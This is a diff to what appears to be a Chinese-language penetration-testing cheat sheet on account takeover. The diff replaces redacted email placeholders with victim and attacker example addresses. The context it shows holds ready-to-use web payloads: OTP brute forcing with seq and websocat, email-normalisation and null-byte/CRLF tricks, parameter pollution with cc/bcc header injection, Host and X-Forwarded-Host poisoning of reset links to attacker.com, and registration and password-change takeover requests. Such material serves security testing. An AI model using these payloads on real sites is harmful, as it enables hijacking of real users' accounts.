@@ -135,7 +135,7 @@ tesseract captcha.png stdout --psm 7 -c tessedit_char_whitelist=0123456789ABCDEF
 
 ```
 code=1234%00    code=1234%0a    code=1234%0d    code=1234%09    code=1234%20
-email=<EMAIL-REDACTED>%00    email=<EMAIL-REDACTED>%0d%0a
+email=victim@test.com%00    email=victim@test.com%0d%0a
 ```
 
 ### 4.3 IP 来源伪造
@@ -195,12 +195,12 @@ seq -w 000000 000999 | websocat -n ws://target/api/verify-ws
 
 | 手法 | Payload |
 |------|---------|
-| 大写变体 | `<EMAIL-REDACTED>` |
-| 子地址 | `<EMAIL-REDACTED>` |
-| 点号 | `<EMAIL-REDACTED>` |
-| 空白字符 | `<EMAIL-REDACTED>%00` / `%20` |
-| 尾部空格 | `<EMAIL-REDACTED> ` |
-| 双 @ | `<EMAIL-REDACTED>@attacker.com` |
+| 大写变体 | `Victim@email.com` |
+| 子地址 | `victim+1@gmail.com` |
+| 点号 | `v.ictim@gmail.com` |
+| 空白字符 | `victim@email.com%00` / `%20` |
+| 尾部空格 | `victim@email.com ` |
+| 双 @ | `victim@gmail.com@attacker.com` |
 | Unicode | 同形字符或软连字符 `\u00AD` |
 
 ### 5.2 用户名枚举
@@ -215,7 +215,7 @@ seq -w 000000 000999 | websocat -n ws://target/api/verify-ws
 POST /api/register HTTP/1.1
 Content-Type: application/json
 
-{"email":"<EMAIL-REDACTED>","password":"attacker_pwd"}
+{"email":"victim@example.com","password":"attacker_pwd"}
 ```
 
 注册端点对已有邮箱执行 upsert 而非拒绝，无需令牌即可接管账户。
@@ -255,7 +255,7 @@ POST /forgot-password HTTP/1.1
 Host: attacker.com
 X-Forwarded-Host: attacker.com
 
-{"email":"<EMAIL-REDACTED>"}
+{"email":"victim@target.com"}
 ```
 
 受害者收到的链接变为 `https://attacker.com/reset?token=TOKEN`。
@@ -263,12 +263,12 @@ X-Forwarded-Host: attacker.com
 ### 6.3 邮箱参数污染
 
 ```http
-email=<EMAIL-REDACTED>&email=<EMAIL-REDACTED>
-{"email":["<EMAIL-REDACTED>","<EMAIL-REDACTED>"]}
-email=<EMAIL-REDACTED>%0A%0Dcc:<EMAIL-REDACTED>
-email=<EMAIL-REDACTED>%0A%0Dbcc:<EMAIL-REDACTED>
-email=<EMAIL-REDACTED>,<EMAIL-REDACTED>
-email=<EMAIL-REDACTED>|<EMAIL-REDACTED>
+email=victim@mail.com&email=attacker@mail.com
+{"email":["victim@mail.com","attacker@mail.com"]}
+email=victim@mail.com%0A%0Dcc:attacker@mail.com
+email=victim@mail.com%0A%0Dbcc:attacker@mail.com
+email=victim@mail.com,attacker@mail.com
+email=victim@mail.com|attacker@mail.com
 ```
 
 ### 6.4 弱令牌分析
@@ -293,7 +293,7 @@ email=<EMAIL-REDACTED>|<EMAIL-REDACTED>
 POST /api/changepass HTTP/1.1
 Content-Type: application/json
 
-{"email":"<EMAIL-REDACTED>","password":"new_password"}
+{"email":"victim@email.com","password":"new_password"}
 ```
 
 ### 6.7 会话轮换暴力
